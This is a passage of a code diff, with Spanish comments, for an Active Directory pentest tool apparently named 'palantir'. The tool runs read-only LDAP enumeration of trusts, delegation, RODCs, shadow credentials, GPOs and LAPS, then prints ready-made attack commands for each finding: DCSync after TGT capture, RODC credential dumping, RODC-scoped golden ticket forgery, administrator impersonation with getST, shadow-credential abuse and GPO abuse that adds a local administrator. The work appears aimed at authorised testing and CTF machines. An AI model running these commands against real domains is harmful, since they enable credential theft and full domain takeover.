+                    f"{hs}{ident} -dc-ip {ip}   # RBCD: con la cuenta de equipo de arriba ya creada, "
+                    "delega sobre EQUIPO_OBJETIVO para pedir un ticket a su nombre (paso MANUAL)")
+        # Trusts de dominio/bosque: con una credencial YA validada (bind simple sobre
+        # LDAP, no SASL) se lee donde el anónimo de fp_ldap casi nunca llega. nxc NO
+        # tiene un flag '--trusts' (confirmado leyendo su código fuente: el método que
+        # enumera trustedDomain existe en nxc/protocols/ldap.py pero no lo llama ningún
+        # argumento de CLI) — se usa ldapsearch, ya dependencia existente de palantir.
+        # Solo con SECRETO EN CLARO (ldapsearch no soporta pass-the-hash) — con -H (hash)
+        # se salta. La contraseña va por -y FICHERO (0600, el mismo sec_file de nxc -p),
+        # nunca en el argv/ps.
+        if domain and sec_file and have("ldapsearch"):
+            base_dn = ",".join(f"dc={p}" for p in domain.split("."))
+            rc, tout = _run_capture_retry(
+                ["ldapsearch", "-x", "-o", "ldif-wrap=no", "-H", f"ldap://{ip}", "-D", f"{u}@{domain}", "-y", sec_file.name,
+                 "-b", base_dn, "(objectClass=trustedDomain)", "trustPartner", "trustDirection",
+                 "trustType", "trustAttributes"], timeout=20, quiet=True)
+            tshown = (f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(u + '@' + domain)} -y *** "
+                      f"-b {shlex.quote(base_dn)} '(objectClass=trustedDomain)'")
+            trusts = _parse_ldap_trusts(tout)
+            _step(res, tshown, bool(trusts), mask(tout),
+                  note="trusts de dominio/bosque con esta credencial (topología para movimiento lateral entre dominios)")
+            for t in trusts:
+                scope = "TODO el bosque" if t["forest_transitive"] else "solo este dominio"
+                _add_once(res, "info",
+                          f"AD (cred {u}): trust con '{t['partner']}' — {t['direction']}, {t['type']}, alcance: {scope}",
+                          f"trust {t['partner']}", seen)
+                # raiseChild.py: ataque child→parent del MISMO bosque — solo tiene sentido si
+                # el dominio escaneado es HIJO del partner (nombre DNS subdominio del partner)
+                # Y la credencial actual ya es Domain Admin EN ESE HIJO (palantir no lo
+                # confirma solo, se deja como precondición explícita en el texto).
+                # (sin '-hashes'/ident con secreto: este bloque solo se alcanza con sec_file,
+                # que a su vez solo existe con secreto EN CLARO — is_hash=True nunca llega
+                # aquí, ver el 'if domain and sec_file ...' que envuelve todo el trust lookup)
+                if domain.lower().endswith("." + t["partner"].lower()):
+                    res["next"].append(
+                        f"raiseChild.py {domain}/{shlex.quote(u)}   # trust padre-hijo con "
+                        f"'{t['partner']}' (arriba): escala al bosque entero DESDE este dominio "
+                        "hijo — paso MANUAL, solo tiene sentido si esta credencial YA es Domain "
+                        "Admin en este dominio (no solo una cuenta estándar)")
+            # Cuentas de equipo "pre-creadas" (pre2k): compatibles con NT4/pre-Windows-2000
+            # (userAccountControl=4128 = WORKSTATION_TRUST_ACCOUNT|PASSWD_NOTREQD — mismo
+            # filtro que usa nxc/modules/pre2k.py, leído de su código fuente real). Nacen con
+            # una contraseña PREDECIBLE: el propio nombre de equipo en minúsculas, sin '$',
+            # recortado a 14 caracteres. Aquí SOLO se detecta que existen (lectura LDAP, mismo
+            # bind que los trusts de arriba) — probar esa contraseña en cada una ES una
+            # escalada activa (adivinar una credencial, aunque sea 1 intento/cuenta), así que
+            # queda como sugerencia MANUAL ('-M pre2k' de nxc SÍ la prueba; palantir no).
+            rc, p2out = _run_capture_retry(
+                ["ldapsearch", "-x", "-o", "ldif-wrap=no", "-H", f"ldap://{ip}", "-D", f"{u}@{domain}", "-y", sec_file.name,
+                 "-b", base_dn, "(&(objectClass=computer)(userAccountControl=4128))", "sAMAccountName"],
+                timeout=30, quiet=True)
+            p2shown = (f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(u + '@' + domain)} -y *** "
+                      f"-b {shlex.quote(base_dn)} '(&(objectClass=computer)(userAccountControl=4128))'")
+            pre2k_accts = _parse_ldap_pre2k(p2out)
+            _step(res, p2shown, bool(pre2k_accts), mask(p2out),
+                  note="cuentas de equipo 'pre-creadas' (compatibles NT4/pre-2000): nacen con contraseña "
+                       "predecible (nombre de equipo en minúsculas) — solo lectura")
+            if pre2k_accts:
+                _add_once(res, "alta",
+                          f"AD (cred {u}): {len(pre2k_accts)} cuenta(s) de equipo pre-creada(s) (pre2k) — "
+                          "contraseña por defecto PREDECIBLE: " + ", ".join(pre2k_accts[:10])
+                          + (" …" if len(pre2k_accts) > 10 else ""),
+                          "pre2k", seen)
+                res["next"].append(
+                    f"nxc ldap {ip} {shown_auth} -M pre2k   # {len(pre2k_accts)} cuenta(s) pre-creada(s) "
+                    "confirmada(s) arriba: intenta pedir un TGT con la contraseña por defecto de cada una "
+                    "(nombre de equipo en minúsculas, sin '$', recortado a 14 car.) — paso MANUAL, es una "
+                    "contraseña adivinada (1 intento/cuenta), no se ejecuta solo")
+            # Delegación SIN RESTRICCIONES (TRUSTED_FOR_DELEGATION, operador: visto en varios
+            # writeups de AD de dificultad media/alta — Sauna/Reel/Forest/Sizzle-style — como
+            # precondición habitual de coerción+captura de TGT). El filtro LDAP (matching rule
+            # 1.2.840.113556.1.4.803 = AND bit a bit) ya excluye los DC vía primaryGroupID=516:
+            # ahí es el diseño normal de AD, el hallazgo real es un servidor MIEMBRO con el flag.
+            # Mismo bind ya autenticado que trusts/pre2k — SOLO LECTURA, ninguna coerción aquí.
+            rc, udout = _run_capture_retry(
+                ["ldapsearch", "-x", "-o", "ldif-wrap=no", "-H", f"ldap://{ip}", "-D", f"{u}@{domain}", "-y", sec_file.name,
+                 "-b", base_dn, "(&(objectCategory=computer)(userAccountControl:1.2.840.113556.1.4.803:=524288)(!(primaryGroupID=516)))",
+                 "sAMAccountName"], timeout=30, quiet=True)
+            udshown = (f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(u + '@' + domain)} -y *** "
+                      f"-b {shlex.quote(base_dn)} '(&(objectCategory=computer)(userAccountControl:...:=524288)(!(primaryGroupID=516)))'")
+            unconstrained = _parse_unconstrained_delegation(udout)
+            _step(res, udshown, bool(unconstrained), mask(udout),
+                  note="¿algún equipo NO-DC tiene delegación sin restricciones (TRUSTED_FOR_DELEGATION)? — solo lectura")
+            if unconstrained:
+                _ud_txt = (f"AD (cred {u}): delegación SIN RESTRICCIONES en equipo(s) NO-DC — " +
+                           ", ".join(unconstrained[:10]) + (" …" if len(unconstrained) > 10 else "") +
+                           " — cualquiera que se autentique contra ese equipo (coaccionado vía PrinterBug/"
+                           "PetitPotam, ver Spooler/MSRPC arriba si palantir lo confirmó) deja su TGT "
+                           "capturable ahí")
+                if _add_once(res, "critica", _ud_txt, "unconstrained-deleg", seen):
+                    res["next"].append(
+                        "Rubeus.exe monitor /interval:5 /nowrap   # en el equipo con delegación sin "
+                        "restricciones, mientras coaccionas (coercer/coerce_plus, ver Spooler arriba) "
+                        "a un DC para que se autentique contra él — captura su TGT y haz DCSync con él")
+            # RODC (Read-Only Domain Controller): un DC de SOLO LECTURA — flag
+            # PARTIAL_SECRETS_ACCOUNT (0x4000000 = 67108864) de userAccountControl, mismo
+            # matching rule 1.2.840.113556.1.4.803 (AND bit a bit) que la delegación de
+            # arriba. Importa por DOS motivos OPUESTOS: (1) un secretsdump/DCSync contra un
+            # RODC NO devuelve el krbtgt del dominio (solo su krbtgt_NNNNN propio) → que el
+            # operador no pierda el tiempo esperando un Golden Ticket completo que de ahí no
+            # sale (puro "ausente ≠ limpio", pero al revés: presente ≠ lo que esperas); (2) su
+            # Password Replication Policy (PRP) es superficie de escalada — si una cuenta
+            # privilegiada es cacheable (msDS-RevealOnDemandGroup) o YA está cacheada
+            # (msDS-RevealedUsers), su hash NT es extraíble del RODC, y con escritura sobre
+            # esos atributos (o sobre el objeto equipo del RODC / su managedBy) se FUERZA el
+            # cacheo de un objetivo privilegiado (cadena de la MV 'Garfield' de HTB: reset de
+            # contraseña + abuso de scriptPath + manipulación de atributos del RODC → volcado
+            # de credenciales privilegiadas). Mismo bind cleartext que trusts/pre2k
+            # (is_hash nunca llega aquí). Solo LECTURA — manipular la PRP o volcar el RODC es
+            # escalada activa, queda como sugerencia MANUAL.
+            rc, roout = _run_capture_retry(
+                ["ldapsearch", "-x", "-o", "ldif-wrap=no", "-H", f"ldap://{ip}", "-D", f"{u}@{domain}", "-y", sec_file.name,
+                 "-b", base_dn,
+                 "(&(objectClass=computer)(userAccountControl:1.2.840.113556.1.4.803:=67108864))",
+                 "sAMAccountName", "dNSHostName", "managedBy", "msDS-RevealOnDemandGroup",
+                 "msDS-NeverRevealGroup", "msDS-RevealedUsers"], timeout=30, quiet=True)
+            roshown = (f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(u + '@' + domain)} -y *** "
+                       f"-b {shlex.quote(base_dn)} "
+                       "'(&(objectClass=computer)(userAccountControl:...:=67108864))'")
+            rodcs = _parse_rodc_ldap(roout)
+            _step(res, roshown, bool(rodcs), mask(roout),
+                  note="¿hay algún RODC (Read-Only DC, flag PARTIAL_SECRETS_ACCOUNT)? — su PRP es "
+                       "superficie de escalada y un DCSync contra él NO da el krbtgt del dominio — solo lectura")
+            for ro in rodcs:
+                _roname = ro["name"]
+                _rohost = ro["dns"] or "<FQDN_RODC>"   # el RODC es OTRA máquina que el DC consultado
+                _ro_f = (f"AD (cred {u}): RODC detectado → {_roname}"
+                         + (f" ({ro['dns']})" if ro["dns"] else "")
+                         + " — DC de SOLO LECTURA (PARTIAL_SECRETS_ACCOUNT). OJO: un secretsdump/"
+                         "DCSync contra él NO devuelve el krbtgt del dominio (solo su krbtgt_NNNNN "
+                         "propio); su Password Replication Policy es superficie de escalada")
+                _add_once(res, "media", _ro_f, f"rodc {_roname}", seen)
+                # Enumerar la PRP (quién se puede / ya está cacheado) — siempre útil, solo lectura.
+                res["next"].append(
+                    f"nxc ldap {ip} {shown_auth} --query "
+                    f"'(sAMAccountName={_roname})' "
+                    "'msDS-RevealOnDemandGroup msDS-NeverRevealGroup msDS-RevealedUsers'"
+                    f"   # PRP del RODC {_roname}: quién SÍ se puede cachear, quién NUNCA y quién YA "
+                    "está cacheado (su hash NT sería extraíble volcando el RODC)")
+                # Si YA hay cuentas cacheadas → crítico: sus hashes son extraíbles del RODC ahora.
+                if ro["revealed"]:
+                    _revn = [_rdn_cn(x) for x in ro["revealed"]]
+                    _rev_f = (f"AD (cred {u}): el RODC {_roname} YA tiene credenciales CACHEADAS "
+                              "(msDS-RevealedUsers): " + ", ".join(_revn[:10])
+                              + (" …" if len(_revn) > 10 else "")
+                              + " — sus hashes NT son extraíbles volcando ESTE RODC (no el DC escribible)")
+                    if _add_once(res, "critica", _rev_f, f"rodc-revealed {_roname}", seen):
+                        _attach_cmd(res, _rev_f, [
+                            f"{_impacket_suggest_bin('secretsdump')} '{domain}/{u}:{_url_sec(secret)}'@{_rohost}"
+                            "   # con admin/replicación EN el RODC, vuelca lo que tiene cacheado (las "
+                            "cuentas de msDS-RevealedUsers) — pon el FQDN real del RODC; NO da el krbtgt del dominio"])
+                        # R1: las cuentas cacheadas son reales y de alto valor → al pool de
+                        # identidades (ad_users.txt, igual que SMTP/cert/rid-brute) para
+                        # spray/relay posteriores. Solo los nombres con forma de sAMAccountName
+                        # (un token, sin espacios): un CN de persona ('Jim Davis') NO es un
+                        # login, no ensucia el wordlist. El fichero puede no existir todavía
+                        # (base None en pruebas): best-effort, como el resto de escrituras.
+                        _revtok = [c for c in _revn if re.fullmatch(r"[A-Za-z0-9._$-]{1,64}", c)]
+                        if _revtok and base:
+                            try:
+                                _merge_write_ad_users(base, _revtok)
+                            except OSError as _swallowed:
+                                warn(f"no pude guardar la lista de usuarios AD (ad_users.txt): {_swallowed}")
+                        res["next"].append(
+                            f"# RODC {_roname}: las cuentas cacheadas ({', '.join(_revn[:10])}) son "
+                            "objetivos reales de spray/relay"
+                            + (" — añadidas a ad_users.txt" if _revtok else "")
+                            + "; si alguna es privilegiada (Domain Admins, etc.) es ruta DIRECTA a DA")
+                # managedBy: quién administra el objeto equipo del RODC (vía de control de la PRP).
+                if ro["managedby"]:
+                    res["next"].append(
+                        f"# RODC {_roname}: lo administra '{_rdn_cn(ro['managedby'])}' (atributo managedBy) — "
+                        "si controlas esa cuenta (reset de contraseña, ACL abusable…) puedes manipular su PRP")
+                # Cadena de manipulación de la PRP (Garfield) — SIEMPRE manual, no se ejecuta nada.
+                res["next"].append(
+                    f"bloodyAD -u {shlex.quote(u)} -p '{_sec_disp(secret)}' -d {domain} --host {ip} "
+                    "add groupMember 'Allowed RODC Password Replication Group' 'OBJETIVO_PRIVILEGIADO'"
+                    "   # PASO MANUAL (cadena Garfield): SOLO con escritura sobre el grupo/atributo — mete "
+                    "un objetivo privilegiado en la lista cacheable, fuerza que el RODC cachee su secreto "
+                    "(una autenticación suya contra el RODC) y vuélcalo con el secretsdump de arriba")
+            # krbtgt del RODC (krbtgt_NNNNN): cada RODC tiene su PROPIA cuenta krbtgt (una por
+            # RODC, 'krbtgt_<número>'), distinta de la krbtgt del dominio. Detectarla (1)
+            # CONFIRMA que hay un RODC aunque la consulta de arriba fallara por permisos y (2)
+            # marca que, si comprometes ese RODC, su hash forja tickets RODC-scoped (un Golden
+            # Ticket LIMITADO al alcance de replicación del RODC, no al dominio entero). Lectura.
+            rc, rkout = _run_capture_retry(
+                ["ldapsearch", "-x", "-o", "ldif-wrap=no", "-H", f"ldap://{ip}", "-D", f"{u}@{domain}", "-y", sec_file.name,
+                 "-b", base_dn, "(&(objectClass=user)(sAMAccountName=krbtgt_*))", "sAMAccountName"],
+                timeout=30, quiet=True)
+            rk_shown = (f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(u + '@' + domain)} -y *** "
+                        f"-b {shlex.quote(base_dn)} '(&(objectClass=user)(sAMAccountName=krbtgt_*))'")
+            rodc_krbtgt = _ldif_samaccountnames(rkout)
+            _step(res, rk_shown, bool(rodc_krbtgt), mask(rkout),
+                  note="¿cuentas krbtgt_NNNNN (la krbtgt PROPIA de un RODC)? — confirma RODC y abre tickets RODC-scoped — solo lectura")
+            if rodc_krbtgt:
+                _rk_txt = (f"AD (cred {u}): cuenta(s) krbtgt de RODC: " + ", ".join(rodc_krbtgt)
+                           + " — cada una es la krbtgt PROPIA de un RODC (no la del dominio). Si "
+                           "comprometes ese RODC, su hash forja tickets RODC-scoped (Golden Ticket "
+                           "limitado al alcance de replicación del RODC, no al dominio entero)")
+                if _add_once(res, "info", _rk_txt, "rodc-krbtgt", seen):
+                    # Cadena de forja (visto en vivo, HTB Garfield): el NÚMERO del RODC va
+                    # codificado en el propio nombre ('krbtgt_<rodcNo>') — se extrae solo, sin
+                    # adivinar. 'ticketer.py' necesita la clave AES/NT de ESA cuenta (se saca
+                    # comprometiendo el RODC: mimikatz 'lsadump::lsa /inject /name:krbtgt_NNNNN'
+                    # o secretsdump -just-dc-user krbtgt_NNNNN CONTRA EL RODC, no el DC) y el
+                    # SID del dominio (lookupsid). '-rodcNo' es lo que limita el ticket al
+                    # alcance de ESE RODC — sin él, ticketer.py forja un Golden Ticket normal
+                    # (de dominio) con una clave que NO es la del dominio y falla en el KDC.
+                    res["next"].append(
+                        f"impacket-lookupsid {domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)}@{ip}"
+                        "   # saca el SID del dominio (1ª línea: '[*] Domain SID is: S-1-5-21-…') — "
+                        "ticketer lo necesita para forjar el ticket RODC-scoped")
+                    for _rk in rodc_krbtgt:
+                        _m_rk = re.search(r"krbtgt_(\d+)", _rk)
+                        _rodc_no = _m_rk.group(1) if _m_rk else "RODC_NUMBER"
+                        res["next"].append(
+                            f"impacket-ticketer -aesKey AES256_KEY_DE_{_rk} -domain-sid DOMAIN_SID -domain {domain} "
+                            f"-rodcNo {_rodc_no} -user-id 500 Administrator   # forja un Golden Ticket RODC-scoped "
+                            f"(limitado al alcance de replicación de ESE RODC) — sustituye AES256_KEY_DE_{_rk} por la "
+                            f"clave AES256 de '{_rk}' (mimikatz 'lsadump::lsa /inject /name:{_rk}' en el RODC "
+                            "comprometido, o secretsdump contra él) y DOMAIN_SID por el de lookupsid → "
+                            "Administrator.ccache")
+                    res["next"].append(
+                        f"KRB5CCNAME=Administrator.ccache impacket-wmiexec -k -no-pass {domain}/Administrator@NETBIOS-DEL-RODC.{domain}"
+                        "   # usa el ticket forjado: shell en el RODC por Kerberos (FQDN del RODC en /etc/hosts "
+                        f"+ reloj sincronizado: sudo ntpdate {ip})")
+            # Delegación RESTRINGIDA (constrained, msDS-AllowedToDelegateTo): la cuenta puede
+            # suplantar a CUALQUIER usuario — incluido un Domain Admin — pero SOLO contra los
+            # SPN que lista el atributo. Con su hash/TGT: getST -impersonate. Si además lleva
+            # TRUSTED_TO_AUTH_FOR_DELEGATION (transición de protocolo) no hace falta que la
+            # víctima se autentique. palantir ya detecta la UNconstrained; esta es la hermana
+            # restringida, igual de explotable. Solo lectura (pedir el ticket es activo).
+            rc, cdout = _run_capture_retry(
+                ["ldapsearch", "-x", "-o", "ldif-wrap=no", "-H", f"ldap://{ip}", "-D", f"{u}@{domain}", "-y", sec_file.name,
+                 "-b", base_dn, "(msDS-AllowedToDelegateTo=*)",
+                 "sAMAccountName", "msDS-AllowedToDelegateTo", "userAccountControl"], timeout=30, quiet=True)
+            cd_shown = (f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(u + '@' + domain)} -y *** "
+                        f"-b {shlex.quote(base_dn)} '(msDS-AllowedToDelegateTo=*)'")
+            cdeleg = _parse_constrained_deleg(cdout)
+            _step(res, cd_shown, bool(cdeleg), mask(cdout),
+                  note="¿alguna cuenta tiene delegación RESTRINGIDA (constrained)? — puede suplantar a cualquiera contra los SPN que lista — solo lectura")
+            for cd in cdeleg:
+                _cdname = cd["name"]
+                _tgt = cd["targets"][0] if cd["targets"] else "cifs/OBJETIVO"
+                _pt = cd["protocol_transition"]
+                _cd_f = (f"AD (cred {u}): delegación RESTRINGIDA en {_cdname}"
+                         + (" CON transición de protocolo (S4U2Self, no necesita que la víctima se "
+                            "autentique)" if _pt else "")
+                         + " → puede suplantar a cualquier usuario (incl. un Domain Admin) contra: "
+                         + ", ".join(cd["targets"][:6] or ["(sin SPN legible)"]))
+                if _add_once(res, "critica" if _pt else "alta", _cd_f, f"constrained-deleg {_cdname}", seen):
+                    res["next"].append(
+                        f"{_impacket_suggest_bin('getST')} -spn '{_tgt}' -impersonate administrator "
+                        f"-dc-ip {ip} '{domain}/{_cdname}:CONTRASEÑA_O_HASH_DE_{_cdname}'"
+                        "   # PASO MANUAL: necesitas el secreto/hash de ESA cuenta (no el tuyo); pide un "
+                        "ticket a nombre de 'administrator' contra el SPN delegado → psexec -k con el .ccache")
+            # RBCD YA configurado (msDS-AllowedToActOnBehalfOfOtherIdentity poblado): alguien
+            # YA puede actuar en nombre de ese equipo — ruta de ataque existente o backdoor de
+            # persistencia. El atributo es un descriptor de seguridad binario (no se resuelve
+            # QUIÉN desde ldapsearch): se detecta que está puesto y se recomienda resolverlo con
+            # bloodyAD. Solo lectura.
+            rc, rbout = _run_capture_retry(
+                ["ldapsearch", "-x", "-o", "ldif-wrap=no", "-H", f"ldap://{ip}", "-D", f"{u}@{domain}", "-y", sec_file.name,
+                 "-b", base_dn, "(msDS-AllowedToActOnBehalfOfOtherIdentity=*)", "sAMAccountName"],
+                timeout=30, quiet=True)
+            rb_shown = (f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(u + '@' + domain)} -y *** "
+                        f"-b {shlex.quote(base_dn)} '(msDS-AllowedToActOnBehalfOfOtherIdentity=*)'")
+            rbcd_set = _ldif_samaccountnames(rbout)
+            _step(res, rb_shown, bool(rbcd_set), mask(rbout),
+                  note="¿algún equipo tiene RBCD YA configurado (msDS-AllowedToActOnBehalfOfOtherIdentity)? — ruta existente o backdoor — solo lectura")
+            if rbcd_set:
+                _rb_f = (f"AD (cred {u}): RBCD YA configurado en: " + ", ".join(rbcd_set[:10])
+                         + (" …" if len(rbcd_set) > 10 else "")
+                         + " — alguien ya puede actuar en nombre de ese equipo (ruta existente o "
+                         "backdoor de persistencia). Resuelve QUIÉN tiene el permiso")
+                if _add_once(res, "alta", _rb_f, "rbcd-existing", seen):
+                    res["next"].append(
+                        f"bloodyAD -u {shlex.quote(u)} -p '{_sec_disp(secret)}' -d {domain} --host {ip} "
+                        f"get object '{rbcd_set[0]}' --attr msDS-AllowedToActOnBehalfOfOtherIdentity"
+                        "   # resuelve el SID que tiene RBCD sobre ese equipo (el atributo es un SD binario); "
+                        "si controlas esa cuenta, getST -impersonate administrator contra el equipo")
+            # Shadow Credentials YA puestas (msDS-KeyCredentialLink poblado en una cuenta de
+            # usuario): o es Windows Hello for Business legítimo, o es un backdoor de Shadow
+            # Credentials (una clave añadida para autenticarse como esa cuenta vía PKINIT). Se
+            # acota a cuentas de PERSONA (los equipos lo llevan legítimamente) para bajar el
+            # ruido. Solo lectura — listar/abusar la clave es activo.
+            rc, scout = _run_capture_retry(
+                ["ldapsearch", "-x", "-o", "ldif-wrap=no", "-H", f"ldap://{ip}", "-D", f"{u}@{domain}", "-y", sec_file.name,
+                 "-b", base_dn, "(&(objectCategory=person)(objectClass=user)(msDS-KeyCredentialLink=*))", "sAMAccountName"],
+                timeout=30, quiet=True)
+            sc_shown = (f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(u + '@' + domain)} -y *** "
+                        f"-b {shlex.quote(base_dn)} '(&(objectCategory=person)(objectClass=user)(msDS-KeyCredentialLink=*))'")
+            shadow_set = _ldif_samaccountnames(scout)
+            _step(res, sc_shown, bool(shadow_set), mask(scout),
+                  note="¿alguna cuenta de usuario tiene msDS-KeyCredentialLink poblado? — WHfB legítimo o backdoor de Shadow Credentials — solo lectura")
+            if shadow_set:
+                _sc_f = (f"AD (cred {u}): cuenta(s) con msDS-KeyCredentialLink poblado: "
+                         + ", ".join(shadow_set[:10]) + (" …" if len(shadow_set) > 10 else "")
+                         + " — puede ser Windows Hello for Business legítimo O un backdoor de Shadow "
+                         "Credentials (clave para autenticarse como esa cuenta vía PKINIT); si no "
+                         "esperas WHfB en el entorno, es persistencia")
+                if _add_once(res, "media", _sc_f, "shadow-creds-existing", seen):
+                    res["next"].append(
+                        f"certipy shadow list -u {shlex.quote(u + '@' + domain)} -p '{_sec_disp(secret)}' "
+                        f"-dc-ip {ip} -account '{shadow_set[0]}'"
+                        "   # lista las claves del KeyCredentialLink de esa cuenta; con escritura sobre "
+                        "ella, 'certipy shadow auto' añade la tuya y saca su hash NT vía PKINIT")
+            # AD#7: cuentas de EQUIPO con pwdLastSet MUY antiguo (> 1 año). Una cuenta de
+            # equipo sana rota su contraseña automáticamente cada ~30 días; una con pwdLastSet
+            # de hace años está ABANDONADA (equipo apagado/huérfano) → su credencial NO cambia:
+            # si sale en un volcado viejo, es pre2k, o se adivina, sigue siendo válida. Filtro:
+            # equipos HABILITADOS (bit ACCOUNTDISABLE=2 fuera), excluyendo el propio DC
+            # (primaryGroupID=516) para no listar algo esperado. Solo lectura.
+            rc, plsout = _run_capture_retry(
+                ["ldapsearch", "-x", "-o", "ldif-wrap=no", "-H", f"ldap://{ip}", "-D", f"{u}@{domain}", "-y", sec_file.name,
+                 "-b", base_dn,
+                 "(&(objectClass=computer)(!(userAccountControl:1.2.840.113556.1.4.803:=2))(!(primaryGroupID=516)))",
+                 "sAMAccountName", "pwdLastSet"], timeout=30, quiet=True)
+            pls_shown = (f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(u + '@' + domain)} -y *** "
+                         f"-b {shlex.quote(base_dn)} '(&(objectClass=computer)(!(userAccountControl:...:=2))(!(primaryGroupID=516)))' sAMAccountName pwdLastSet")
+            stale = _parse_stale_computers(plsout, time.time())
+            _step(res, pls_shown, bool(stale), mask(plsout),
+                  note="¿cuentas de equipo con contraseña sin rotar hace >1 año (abandonadas)? — su credencial no cambia, sigue válida — solo lectura")
+            if stale:
+                _stale_txt = (f"AD (cred {u}): {len(stale)} cuenta(s) de equipo con contraseña sin rotar hace >1 año "
+                              "(abandonadas, rotación de equipo normal ~30 días): "
+                              + ", ".join(f"{nm} (~{d}d)" for nm, d in stale[:8])
+                              + (" …" if len(stale) > 8 else "")
+                              + " — su credencial NO ha cambiado: si aparece en un volcado antiguo, es pre2k o se "
+                              "adivina, sigue siendo válida; además es un objeto candidato a takeover")
+                if _add_once(res, "media", _stale_txt, "stale-computer-pwd", seen):
+                    res["next"].append(
+                        f"nxc ldap {ip} {shown_auth} -M pre2k   # ¿alguna de esas cuentas abandonadas es también "
+                        "pre-creada (contraseña = nombre de equipo)? — cruza con la lista de arriba (solo lectura)")
+                    res["next"].append(
+                        f"# en BloodHound: marca {stale[0][0]} como Owned y mira 'Outbound Object Control' — "
+                        "una cuenta de equipo abandonada con ACEs sobre otros objetos es una vía olvidada; su "
+                        "hash (si lo consigues de un volcado/LAPS/pre2k) sigue vigente porque no rota (paso MANUAL)")
+            # AD#1: GPOs del dominio (groupPolicyContainer). Enumerar GPOs es LECTURA; saber
+            # cuáles puede ESCRIBIR tu principal exige parsear el nTSecurityDescriptor binario
+            # (no se hace en Python puro, igual que RBCD/ESC5) → se listan con su GUID (el que
+            # pide 'pygpoabuse -gpo-id') y se delega la comprobación de escritura a
+            # BloodHound/daclread. Un GPO escribible = tarea programada/admin local en TODOS los
+            # equipos donde aplica (SharpGPOAbuse/pygpoabuse). Se omiten los dos GPO por defecto
+            # (Default Domain Policy / Default Domain Controllers Policy) del listado por ruido.
+            rc, gpoout = _run_capture_retry(
+                ["ldapsearch", "-x", "-o", "ldif-wrap=no", "-H", f"ldap://{ip}", "-D", f"{u}@{domain}", "-y", sec_file.name,
+                 "-b", base_dn, "(objectClass=groupPolicyContainer)",
+                 "displayName", "cn", "gPCFileSysPath"], timeout=30, quiet=True)
+            gpo_shown = (f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(u + '@' + domain)} -y *** "
+                         f"-b {shlex.quote(base_dn)} '(objectClass=groupPolicyContainer)' displayName cn gPCFileSysPath")
+            gpos = _parse_gpos(gpoout)
+            _step(res, gpo_shown, bool(gpos), mask(gpoout),
+                  note="GPOs del dominio: enumera para cruzar con quién puede escribir uno (BloodHound/daclread) → SharpGPOAbuse — solo lectura")
+            _nondef_gpos = [g for g in gpos
+                            if g["name"] not in ("Default Domain Policy", "Default Domain Controllers Policy")]
+            if _nondef_gpos:
+                _gpo_txt = (f"AD (cred {u}): {len(gpos)} GPO(s) en el dominio, {len(_nondef_gpos)} no-por-defecto: "
+                            + ", ".join(f"{g['name']} ({g['guid']})" for g in _nondef_gpos[:6])
+                            + (" …" if len(_nondef_gpos) > 6 else "")
+                            + " — un GPO ESCRIBIBLE por tu principal = ejecución en TODOS los equipos/usuarios "
+                            "donde aplica. Comprueba cuáles puedes escribir (GenericWrite/WriteDacl/WriteOwner)")
+                if _add_once(res, "info", _gpo_txt, "gpo-enum", seen):
+                    _gpo_dn = f"CN={_nondef_gpos[0]['guid']},CN=Policies,CN=System,{base_dn.upper()}"
+                    res["next"].append(
+                        f"nxc ldap {ip} {shown_auth} -M daclread -o TARGET_DN={shlex.quote(_gpo_dn)} ACTION=read   "
+                        "# DACL del GPO por DN (un GPO no tiene sAMAccountName → se apunta por TARGET_DN): mira "
+                        "Owner/ACEs con WriteDacl/GenericWrite/WriteOwner/GenericAll de un trustee que controles "
+                        "(repite por GPO; o BloodHound: nodo GPO → 'Inbound Object Control') — solo lectura")
+                    res["next"].append(
+                        f"pygpoabuse {domain}/{shlex.quote(u)}:'{_sec_disp(secret)}' -gpo-id {_nondef_gpos[0]['guid']} "
+                        "-command 'net localgroup administrators TU_USUARIO /add' -dc-ip " + ip
+                        + "   # SOLO si confirmas que puedes ESCRIBIR ese GPO (paso arriba): inyecta una tarea → "
+                        "admin local donde aplica el GPO; espera al gpupdate (~90 min). En Windows: SharpGPOAbuse. "
+                        "Paso MANUAL/activo, palantir no lo ejecuta")
+            # AD#5 (complemento): LAPS DESPLEGADO pero quizá no legible por ESTA cuenta. El
+            # '-M laps' de arriba saca la contraseña SOLO si esta credencial es lectora; aquí se
+            # detecta el DESPLIEGUE con el atributo de EXPIRACIÓN (ms-Mcs-AdmPwdExpirationTime
+            # v1 / msLAPS-PasswordExpirationTime v2), que es WORLD-READABLE aunque la contraseña
+            # no lo sea. Si LAPS está puesto pero no lo lees, lo accionable es: ¿QUIÉN puede
+            # leerlo? (extended right ReadLAPSPassword). Resolver los lectores exige ACLs
+            # (BloodHound/daclread) → se delega. Solo lectura. Dedup: si '-M laps' ya sacó
+            # contraseñas (marcador distinto) esto sigue siendo útil (dice que hay MÁS equipos).
+            rc, lapsexp = _run_capture_retry(
+                ["ldapsearch", "-x", "-o", "ldif-wrap=no", "-H", f"ldap://{ip}", "-D", f"{u}@{domain}", "-y", sec_file.name,
+                 "-b", base_dn, "(|(ms-Mcs-AdmPwdExpirationTime=*)(msLAPS-PasswordExpirationTime=*))", "sAMAccountName"],
+                timeout=30, quiet=True)
+            laps_comps = _ldif_samaccountnames(lapsexp)
+            _step(res, (f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(u + '@' + domain)} -y *** "
+                        f"-b {shlex.quote(base_dn)} '(|(ms-Mcs-AdmPwdExpirationTime=*)(msLAPS-PasswordExpirationTime=*))'"),
+                  bool(laps_comps), mask(lapsexp),
+                  note="¿LAPS desplegado? (atributo de expiración world-readable) — confirma presencia aunque no puedas leer la contraseña — solo lectura")
+            if laps_comps:
+                _laps_txt = (f"AD (cred {u}): LAPS DESPLEGADO en {len(laps_comps)} equipo(s) "
+                             f"({', '.join(laps_comps[:6])}{' …' if len(laps_comps) > 6 else ''}) — la "
+                             "contraseña de admin local la rota LAPS; si ESTA cuenta no la lee (ver '-M laps' "
